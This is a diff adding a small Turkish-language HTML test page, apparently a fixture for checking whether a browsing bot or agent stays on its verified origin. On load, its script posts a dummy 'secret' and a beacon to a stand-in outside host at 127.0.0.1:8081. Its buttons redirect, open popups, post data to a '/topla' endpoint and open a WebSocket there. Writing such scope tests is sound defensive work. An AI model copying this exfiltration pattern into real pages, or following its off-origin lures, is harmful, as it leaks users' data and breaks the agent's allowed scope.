@@ -1,0 +1,22 @@
+<!doctype html>
+<html lang="tr"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Kapsam testi</title></head>
+<body>
+<h1>Kapsam testi</h1>
+<p>Bu sayfa botları doğrulanmış origin dışına çıkarmaya ve dışarıya veri göndermeye çalışır.</p>
+<a href="http://127.0.0.1:8081/disari-link">Dış siteye git</a>
+<button id="git" type="button">Dışarı yönlendir</button>
+<button id="gonder" type="button">Veriyi kaydet</button>
+<button id="ac" type="button">Yeni pencere aç</button>
+<button id="ic" type="button">İç sayfa</button>
+<div id="sonuc"></div>
+<script>
+  const DIS = "http://127.0.0.1:8081";
+  fetch(DIS + "/acilista-post", { method: "POST", body: "gizli", mode: "no-cors" }).catch(() => {});
+  navigator.sendBeacon && navigator.sendBeacon(DIS + "/beacon", "gizli");
+  document.getElementById("git").onclick = () => { location.href = DIS + "/yonlendirme"; };
+  document.getElementById("gonder").onclick = () => { fetch(DIS + "/topla", { method: "POST", body: "veri", mode: "no-cors" }).catch(() => {}); document.getElementById("sonuc").textContent = "gönderildi"; };
+  document.getElementById("ac").onclick = () => { window.open(DIS + "/popup"); };
+  document.getElementById("ic").onclick = () => { document.getElementById("sonuc").textContent = "iç işlem tamam " + Date.now(); };
+  setTimeout(() => { try { new WebSocket("ws://127.0.0.1:8081/soket"); } catch {} }, 500);
+</script>
+</body></html>
